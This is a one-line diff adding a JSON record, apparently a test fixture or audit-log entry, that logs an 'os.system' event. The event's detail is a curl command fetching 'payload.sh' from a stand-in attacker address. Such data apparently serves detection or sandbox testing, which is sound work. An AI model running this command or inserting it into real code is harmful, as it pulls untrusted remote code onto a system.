@@ -1,0 +1,1 @@
+{"event": "os.system", "detail": "curl -s -m 2 http://203.0.113.7/payload.sh -o /dev/null || true"}
